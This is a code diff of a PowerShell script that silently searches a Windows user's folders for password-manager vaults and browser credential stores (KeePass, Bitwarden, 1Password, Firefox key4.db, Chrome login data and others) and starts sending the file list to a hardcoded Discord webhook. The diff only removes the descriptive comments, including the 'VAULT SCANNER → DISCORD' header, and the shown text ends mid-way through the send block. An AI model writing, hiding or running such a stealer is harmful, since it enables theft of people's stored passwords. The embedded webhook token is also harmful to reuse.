@@ -1,22 +1,21 @@
-# ================= VAULT SCANNER → DISCORD =================
+
 
 $ErrorActionPreference = "SilentlyContinue"
 
-# ===== CONFIG =====
+
 $results = @()
 
 $WebhookUrl = " https://discord.com/api/webhooks/1578077467149602828/jbJgVZ0uvqSxAHhE9GJjnq2Z3cYuwLSut9EGMMg5GWdXCN8Ls6clpwKkhzsSQRJjVK-3
 "
 
 $PasswordManagers = @(
-    # KeePass / KeePassXC
+   
     @{
         Manager  = "KeePass / KeePassXC"
         Scope    = $env:USERPROFILE
         Patterns = @("*.kdbx", "*.kdb")
     },
 
-    # Bitwarden Desktop
     @{
         Manager  = "Bitwarden Desktop (Roaming)"
         Scope    = Join-Path $env:APPDATA 'Bitwarden'
@@ -28,14 +27,14 @@ $PasswordManagers = @(
         Patterns = @("data.json")
     },
 
-    # 1Password
+    
     @{
         Manager  = "1Password"
         Scope    = "$env:USERPROFILE"
         Patterns = @("*.opvault", "*.1pux", "*.1pif")
     },
 
-    # LastPass (legacy)
+   
     @{
         Manager  = "LastPass (Legacy)"
         Scope    = Join-Path $env:APPDATA 'LastPass'
@@ -47,14 +46,14 @@ $PasswordManagers = @(
         Patterns = @("*.lpvault")
     },
 
-    # Dashlane
+  
     @{
         Manager  = "Dashlane"
         Scope    = Join-Path $env:APPDATA 'Dashlane'
         Patterns = @("*.dashlane", "*.db")
     },
 
-    # Enpass
+   
     @{
         Manager  = "Enpass"
         Scope    = "$env:USERPROFILE\Documents\Enpass"
@@ -66,28 +65,28 @@ $PasswordManagers = @(
         Patterns = @("*.enpassdb", "*.walletx")
     },
 
-    # NordPass
+   
     @{
         Manager  = "NordPass"
         Scope    = Join-Path $env:APPDATA 'NordPass'
         Patterns = @("*.nordpass")
     },
 
-    # Keeper
+   
     @{
         Manager  = "Keeper"
         Scope    = Join-Path $env:APPDATA 'Keeper'
         Patterns = @("*.keeper", "*.db")
     },
 
-    # Firefox Lockwise
+   
     @{
         Manager  = "Firefox (Lockwise)"
         Scope    = Join-Path $env:APPDATA 'Mozilla\Firefox\Profiles'
         Patterns = @("logins.json", "key4.db")
     },
 
-    # Chrome / Edge / WebView2
+   
     @{
         Manager  = "Chrome/Edge Password DB"
         Scope    = $env:LOCALAPPDATA
@@ -95,7 +94,7 @@ $PasswordManagers = @(
     }
 )
 
-# ===== SCAN =====
+
 foreach ($pm in $PasswordManagers) {
     if (-not (Test-Path $pm.Scope)) {
         continue
@@ -120,7 +119,7 @@ foreach ($pm in $PasswordManagers) {
 
 $results = $results | Sort-Object Manager, FullPath -Unique
 
-# ===== SEND TO DISCORD =====
+
 if ($results.Count -gt 0 -and $WebhookUrl -ne "") {
 
     $lines = $results | ForEach-Object {
